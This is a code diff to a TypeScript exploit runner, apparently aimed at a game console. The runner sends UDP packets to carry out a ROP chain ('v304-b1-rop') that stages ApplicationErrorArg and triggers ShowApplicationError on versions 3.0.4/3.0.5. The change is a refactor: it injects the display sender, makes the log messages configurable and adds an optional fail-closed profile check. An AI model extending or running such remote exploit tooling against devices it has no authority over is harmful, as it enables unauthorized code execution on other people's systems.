@@ -187,10 +187,21 @@ export interface AutoDeps {
   stageN1Display: typeof stageN1Display;
   sendK1: typeof sendK1;
   sendL3: typeof sendL3;
+  /** v3 display sender; defaults to the production V3-A/V3-B clean-return display. */
+  sendV3Display: typeof sendV304SurvivableDisplayPackets;
+  /** Human-readable description used in the v3 [5/6] pre-display log line. */
+  v3DisplayDescription: string;
+  /** Optional override for the v3 [6/6] completion log line. */
+  v3DoneDescription: string | null;
+  /** Optional fail-closed check invoked with the resolved runtime profile before any display stage. */
+  enforceDisplayProfile: ((profile: VersionProfile) => void) | null;
   createUdpSocket: () => UdpSocket;
   bindWithContext: typeof bindWithContext;
   delay: typeof delay;
 }
+
+const DEFAULT_V3_DISPLAY_DESCRIPTION =
+  "staging ApplicationErrorArg via V3-A clean writes then V3-B ShowApplicationError(S)";
 
 function defaultAutoDeps(): AutoDeps {
   return {
@@ -203,6 +214,10 @@ function defaultAutoDeps(): AutoDeps {
     stageN1Display,
     sendK1,
     sendL3,
+    sendV3Display: sendV304SurvivableDisplayPackets,
+    v3DisplayDescription: DEFAULT_V3_DISPLAY_DESCRIPTION,
+    v3DoneDescription: null,
+    enforceDisplayProfile: null,
     createUdpSocket: () => new UdpSocket(),
     bindWithContext,
     delay
@@ -374,13 +389,14 @@ export async function runExploitAuto(
           `(native 0x${profile.sdkBaseFromMain.toString(16)} + Switch 2 compat modules)`
       );
     }
+    deps.enforceDisplayProfile?.(runtimeProfile);
 
     if (profile.chain === "v304-b1-rop") {
       // v3 family (unified profile valid for 3.0.4 and 3.0.5): never send
       // N-1/K-1/L-3; stage ApplicationErrorArg with V3-A and call V3-B.
       logger.info(
         `[5/6] Selected unified v3 profile ${profile.id} (valid for 3.0.4/3.0.5); skipping N-1/K-1/L-3, ` +
-          "staging ApplicationErrorArg via V3-A clean writes then V3-B ShowApplicationError(S)..."
+          `${deps.v3DisplayDescription}...`
       );
       if (socketB === null) {
         socketB = deps.createUdpSocket();
@@ -389,7 +405,7 @@ export async function runExploitAuto(
       } else {
         logger.debug(`[5/6] Using reserved source B on ${socketB.boundAddress()}`);
       }
-      const summary = await sendV304SurvivableDisplayPackets(
+      const summary = await deps.sendV3Display(
         options,
         runtimeProfile,
         socketB,
@@ -398,11 +414,15 @@ export async function runExploitAuto(
         "[5/6]",
         deps.delay
       );
-      logger.info(
-        `[6/6] Done: auto selected profile ${profile.id} (family=v3) and sent ${summary.stagingPackets} V3-A ` +
-          `clean writes + 1 V3-B ShowApplicationError call (packets=${summary.packetsSent}); no N-1/K-1/L-3; ` +
-          "applet blocks while open, game resumes cleanly after dismissal."
-      );
+      if (deps.v3DoneDescription !== null) {
+        logger.info(`[6/6] Done: auto selected profile ${profile.id} (family=v3): ${deps.v3DoneDescription}`);
+      } else {
+        logger.info(
+          `[6/6] Done: auto selected profile ${profile.id} (family=v3) and sent ${summary.stagingPackets} V3-A ` +
+            `clean writes + 1 V3-B ShowApplicationError call (packets=${summary.packetsSent}); no N-1/K-1/L-3; ` +
+            "applet blocks while open, game resumes cleanly after dismissal."
+        );
+      }
       return {
         profileId: profile.id,
         family: selectedFamily,
